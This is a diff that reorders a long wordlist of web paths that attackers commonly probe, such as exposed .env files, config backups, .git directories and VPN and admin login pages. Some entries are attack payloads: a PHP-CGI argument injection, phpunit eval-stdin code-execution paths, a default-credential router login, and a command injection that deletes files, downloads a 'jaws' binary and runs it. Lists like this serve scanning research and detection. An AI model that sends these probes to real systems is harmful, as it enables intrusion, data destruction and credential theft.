@@ -292,6 +292,7 @@ actuator/health
 wp-config.php~
 .env.config
 .env.uat
+api/
 build/.env
 config/database.php
 config/database.yml
@@ -299,7 +300,6 @@ config/database.yml
 .env.preprod
 HNAP1
 actuator/env
-api/
 app/.git/config
 files/
 api.ipinfo.io:443
@@ -337,13 +337,13 @@ dqgqoeCXckuwPtxov
 index.php?%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
 laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+openapi.json
 wp-config.php.orig
 yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env.1
 .env.sandbox
 configuration/.env
-openapi.json
 .env.test.local
 ?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 conf/.env
@@ -465,6 +465,7 @@ abc6
 abc8
 compose/.env
 config.php.old
+global-protect/login.esp
 owa/auth/x.js
 register
 vendor/.env
@@ -500,7 +501,7 @@ credentials.py
 current/.env
 druid/index.html
 frontend/.env.local
-global-protect/login.esp
+index.php
 php/.env
 var/www/.env
 webpages/login.html
@@ -517,7 +518,6 @@ config.yml
 config/environment.rb
 django/settings.py
 hudson
-index.php
 logon/LogonPoint/index.html
 logon/LogonPoint/tmindex.html
 php_info.php
@@ -635,6 +635,7 @@ api/metrics/run
 app-ads.txt
 app/config.php
 application-prod.properties
+auth/login
 cgi-bin/welcome
 cgi-mod/index.cgi
 configuration.php.bak
@@ -649,6 +650,7 @@ kubeconfig
 lib/.env
 nginx/.env
 panel/.env
+phpmyadmin/
 rest/applinks/1.0/manifest
 sonicui/7/login/
 wp-admin/
@@ -674,6 +676,7 @@ auth1.html
 backup.bak
 backup.tgz
 build.gradle
+cgi-bin/home.tcl
 compose.yml
 config/mail.php
 console
@@ -698,11 +701,11 @@ login.php
 new/.env.local
 new/.env.staging
 parameters.yml
-phpmyadmin/
 rdweb
 redmine/.env
 setup.php
 site.sql
+sitecore/login
 sitemaps/.env
 sslvpn/Login/Login
 sslvpnLogin.html
@@ -712,6 +715,7 @@ tests/.env
 tools/.env
 users/sign_in
 web/.git/config
+weblogin.cgi
 wp-blog-header.php
 wp-config.php.gz
 wp-config.php.zip
@@ -754,7 +758,6 @@ appliance
 auth
 auth/admin
 auth/admin/master/console/
-auth/login
 authorization.do
 aws/credentials
 backend/.env.production
@@ -762,7 +765,6 @@ bitbucket-pipelines.yml
 blogs/.env
 boaform/admin/formLogin?username=adminisp&psd=adminisp
 bootstrap/.env
-cgi-bin/home.tcl
 client
 config/db.php
 configurations
@@ -807,7 +809,6 @@ secure/Dashboard.jspa
 sellers.json
 serverless.yaml
 serverless.yml
-sitecore/login
 solr/
 sources/.env
 swagger-ui.html
@@ -818,7 +819,6 @@ web/login
 webapps/login
 webclient/Login.xhtml
 webconsole
-weblogin.cgi
 webui/
 wp-content/uploads/pentest_proof_6c9f30.php
 .DS_Store
@@ -1032,6 +1032,7 @@ s3/.env.bak
 s3/bucket.env
 s3cmd.ini
 settings.xml
+shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 sites/.env
 src/config.js
 ssl.key
@@ -1197,7 +1198,6 @@ secret/config.json
 secrets/config.json
 service-account-credentials.json
 service_account.json
-shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 stub_status
 symfony/.env
 template/.env
@@ -2203,6 +2203,7 @@ src/__tests__/__fixtures__/typeScriptProject/.env
 src/__tests__/__fixtures__/typeScriptVisualizeProject/.env
 src/config.json
 srv/app/.env
+ssl-vpn/prelogin.esp
 ssl/.env
 stackato-pkg/.env
 start.aspx
@@ -4636,7 +4637,9 @@ git/xipada/.env
 github-connect/.env
 github/.env
 glimpse.axd
+global-protect/prelogin.esp
 global.asax
+globalprotect/login.esp
 glpi/status.php
 glpi2/status.php
 go.sum
@@ -8210,7 +8213,6 @@ src/settings.py?v=18e6211fb1535bfd
 ssh-config.json
 ssl-vpn/
 ssl-vpn/login.esp
-ssl-vpn/prelogin.esp
 ssl-vpn/prelogin.esp?tmp=tmp&clientVer=4100&clientos=Windows
 sslvpn
 sslvpn/js/login.js?q=00000000000000000000000000000000
